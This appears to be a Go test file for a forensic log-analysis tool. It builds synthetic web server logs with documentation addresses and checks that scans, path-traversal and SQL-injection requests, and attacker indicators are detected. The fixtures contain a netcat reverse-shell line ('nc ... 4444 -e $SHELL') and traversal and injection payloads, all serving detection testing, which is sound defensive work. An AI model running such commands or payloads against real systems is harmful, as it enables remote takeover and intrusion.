@@ -1,0 +1,194 @@
+package command
+
+import (
+	"fmt"
+	"os"
+	"path/filepath"
+	"strings"
+	"testing"
+	"time"
+
+	"github.com/get-sybers/slopmop/internal/golden"
+	"github.com/get-sybers/slopmop/internal/indicator"
+)
+
+// apacheLog is a combined log of httpd: a client that misses thirty paths,
+// a traversal and an injected query from it, and a visitor.
+func apacheLog() string {
+	var b strings.Builder
+	for i := range 30 {
+		fmt.Fprintf(&b, "203.0.113.80 - - [08/Sep/2026:04:00:%02d +0000] \"GET /w%d HTTP/1.1\" 404 153 \"-\" \"gobuster/3.6\"\n", i, i)
+	}
+	b.WriteString(`203.0.113.80 - - [08/Sep/2026:04:01:00 +0000] "GET /download?f=..%2F..%2Fetc%2Fhosts HTTP/1.1" 200 120 "-" "python-requests/2.34.2"` + "\n")
+	b.WriteString(`203.0.113.80 - - [08/Sep/2026:04:01:01 +0000] "GET /item?id=1%20AND%205361=5361 HTTP/1.1" 200 120 "-" "python-requests/2.34.2"` + "\n")
+	b.WriteString(`198.51.100.30 - - [08/Sep/2026:04:01:02 +0000] "GET /search?q=select HTTP/1.1" 200 900 "-" "Example Browser/2.0"` + "\n")
+	return b.String()
+}
+
+// webLogFolder writes the logs of a web server a worker reached, and a
+// script it left there after them, each modified at a time of its own.
+// Every address is a documentation address.
+func webLogFolder(t *testing.T) string {
+	t.Helper()
+	webLogs := []struct{ path, text string }{
+		{"inetpub/logs/LogFiles/W3SVC1/u_ex261209.log", "#Software: Microsoft Internet Information Services 10.0\r\n" +
+			"#Version: 1.0\r\n" +
+			"#Date: 2026-12-09 09:01:15\r\n" +
+			"#Fields: date time s-ip cs-method cs-uri-stem cs-uri-query s-port cs-username c-ip cs(User-Agent) cs(Referer) sc-status sc-substatus sc-win32-status time-taken\r\n" +
+			"2026-12-09 09:01:15 192.0.2.10 GET /Reports/browse - 443 - 203.0.113.77 Example+Client/1.0 - 404 0 2 15\r\n" +
+			"2026-12-09 09:01:16 192.0.2.10 POST /Reports/Pages/Report.aspx id=7 443 admin 203.0.113.77 Example+Client/1.0 - 500 0 0 1247\r\n"},
+		{"var/log/nginx/access.log", `198.51.100.20 - - [08/Sep/2026:03:12:44 +0000] "GET /login?user=alice@corp.example HTTP/1.1" 200 5120 "-" "Example Browser/2.0"
+203.0.113.77 - alice [08/Sep/2026:03:12:46 +0000] "GET /files/report.pdf HTTP/1.1" 200 300 "-" "Example Client/1.0"
+203.0.113.77 - - [08/Sep/2026:03:12:47 +0000] "GET /backup HTTP/1.1" 404 153 "-" "Fuzz Faster U Fool v2.1.0-dev"
+`},
+		{"var/log/apache2/access.log", apacheLog()},
+		{"var/tmp/u.sh", "nc 203.0.113.77 4444 -e $SHELL\n"},
+	}
+	folder := t.TempDir()
+	at := time.Date(2026, 12, 9, 10, 0, 0, 0, time.UTC)
+	for i, f := range webLogs {
+		path := filepath.Join(folder, filepath.FromSlash(f.path))
+		if err := os.MkdirAll(filepath.Dir(path), 0o700); err != nil {
+			t.Fatal(err)
+		}
+		if err := os.WriteFile(path, []byte(f.text), 0o600); err != nil {
+			t.Fatal(err)
+		}
+		when := at.Add(time.Duration(i) * time.Minute)
+		if err := os.Chtimes(path, when, when); err != nil {
+			t.Fatal(err)
+		}
+	}
+	return folder
+}
+
+// A log exposes nothing and names no target: its directives are no field
+// and value, and what a server was asked is no value an agent held. An
+// address a later script names is prior though a log holds it.
+func TestReportLogExposesNothing(t *testing.T) {
+	_, saved := report(t, webLogFolder(t))
+	for _, row := range rows(t, filepath.Join(saved, "exposure.csv")) {
+		if row["files"] != "var/tmp/u.sh:1" {
+			t.Errorf("the exposure lists %v of %v, which only a log holds", row["value"], row["files"])
+		}
+	}
+	for _, tt := range []struct {
+		row  map[string]string
+		want map[string]any
+	}{
+		{map[string]string{"kind": "ip", "value": "203.0.113.77"}, map[string]any{"origin": "prior", "from": nil, "scripts": "var/tmp/u.sh:1"}},
+	} {
+		row := find(t, rows(t, filepath.Join(saved, "targeted.json")), tt.row)
+		for key, want := range tt.want {
+			if row[key] != want {
+				t.Errorf("%v: %s = %v, want %v", tt.row, key, row[key], want)
+			}
+		}
+	}
+	for _, row := range rows(t, filepath.Join(saved, "findings.json")) {
+		switch {
+		case row["finding"] == "AccountDiscovery", row["indicator"] == "192.0.2.10":
+			t.Errorf("a log shows %v %v", row["finding"], row["indicator"])
+		}
+	}
+}
+
+// A tool is named by the user agent it sends: its finding lists the log and
+// the request, and the tactic of its command.
+func TestReportNamesAToolByItsUserAgent(t *testing.T) {
+	_, saved := report(t, webLogFolder(t))
+	row := find(t, rows(t, filepath.Join(saved, "findings.json")), map[string]string{"finding": "ffuf"})
+	for key, want := range map[string]any{"tool": "attack", "files": "var/log/nginx/access.log", "severity": "medium"} {
+		if row[key] != want {
+			t.Errorf("ffuf: %s = %v, want %v", key, row[key], want)
+		}
+	}
+	evidence, _ := row["evidence"].([]any)
+	if len(evidence) != 1 {
+		t.Fatalf("ffuf: evidence = %v, want the one request", row["evidence"])
+	}
+	line := evidence[0].(map[string]any)
+	if line["line"] != float64(3) || line["text"] != "2026-09-08T03:12:47Z 203.0.113.77 GET 404 /backup" {
+		t.Errorf("ffuf: the request = %v", line)
+	}
+	if file := find(t, rows(t, filepath.Join(saved, "files.csv")), map[string]string{"name": "var/log/nginx/access.log"}); file["known"] != "ffuf" {
+		t.Errorf("files.csv gives the log the tools %v, want ffuf", file["known"])
+	}
+}
+
+// A request shows an activity by its shape: the finding names the client
+// that asked and what a traversal leads to, and the assessment answers it.
+// The client acted and was not acted on, so it is no target.
+func TestReportFindsActivitiesInRequests(t *testing.T) {
+	readout, saved := report(t, webLogFolder(t))
+	if _, targeted, _ := strings.Cut(readout, "\nTargeted"); strings.Contains(targeted, "Asked by") {
+		t.Errorf("the Targeted section lists the client that asked:\n%s", targeted)
+	}
+	findings := rows(t, filepath.Join(saved, "findings.json"))
+	for _, tt := range []struct {
+		finding string
+		want    map[string]any
+	}{
+		{"WordlistScan", map[string]any{"tactic": "Reconnaissance", "attack": "T1595.003", "ip": "203.0.113.80", "files": "var/log/apache2/access.log"}},
+		{"PathTraversalRequest", map[string]any{"tactic": "InitialAccess", "attack": "T1190", "ip": "203.0.113.80", "file": "etc/hosts", "severity": "high", "targets": "file etc/hosts"}},
+		{"SqlInjectionRequest", map[string]any{"tactic": "InitialAccess", "attack": "T1190", "ip": "203.0.113.80"}},
+		{"gobuster", map[string]any{"tactic": "Reconnaissance", "tool": "attack"}},
+	} {
+		row := find(t, findings, map[string]string{"finding": tt.finding})
+		for key, want := range tt.want {
+			if row[key] != want {
+				t.Errorf("%s: %s = %v, want %v", tt.finding, key, row[key], want)
+			}
+		}
+	}
+	report := rows(t, filepath.Join(saved, "report.json"))
+	for _, item := range []string{"Public-facing application attacked", "Targets scanned", "Fix the attacked application", "Review what the scan found"} {
+		find(t, report, map[string]string{"item": item})
+	}
+}
+
+// Only the requests of a client that shows something are read for
+// indicators; a visitor's are not, and neither is the site a tool names in
+// its own user agent.
+func TestReportReadsIndicatorsOfClientsThatShowSomething(t *testing.T) {
+	_, saved := report(t, webLogFolder(t))
+	if copied(t, saved) {
+		golden.Check(t, "weblog-findings-csv", []byte(readFile(t, filepath.Join(saved, "findings.csv"))))
+	}
+	indicators := map[string]string{}
+	for _, row := range rows(t, filepath.Join(saved, "findings.json")) {
+		if value, ok := row["indicator"].(string); ok {
+			indicators[value], _ = row["files"].(string)
+		}
+	}
+	for _, want := range []string{"203.0.113.77", "203.0.113.80", "Fuzz Faster U Fool v2.1.0-dev", "gobuster/3.6", "python-requests/2.34.2"} {
+		if _, ok := indicators[want]; !ok {
+			t.Errorf("%s is no indicator: %v", want, indicators)
+		}
+	}
+	for _, visitor := range []string{"198.51.100.20", "198.51.100.30", "alice@corp.example", "corp.example", "Example Browser/2.0", "192.0.2.10"} {
+		if files, ok := indicators[visitor]; ok {
+			t.Errorf("%s is an indicator of %s", visitor, files)
+		}
+	}
+}
+
+// The type the trace gives a user agent is one indicators.json declares.
+func TestCheckTraced(t *testing.T) {
+	patterns, err := indicator.LoadPatterns()
+	if err != nil {
+		t.Fatal(err)
+	}
+	for _, tt := range []struct {
+		name  string
+		table indicator.Table
+		ok    bool
+	}{
+		{"the table", patterns, true},
+		{"a table without the type", indicator.Table{}, false},
+	} {
+		if err := checkTraced(tt.table); (err == nil) != tt.ok {
+			t.Errorf("%s: checkTraced = %v, want ok %v", tt.name, err, tt.ok)
+		}
+	}
+}
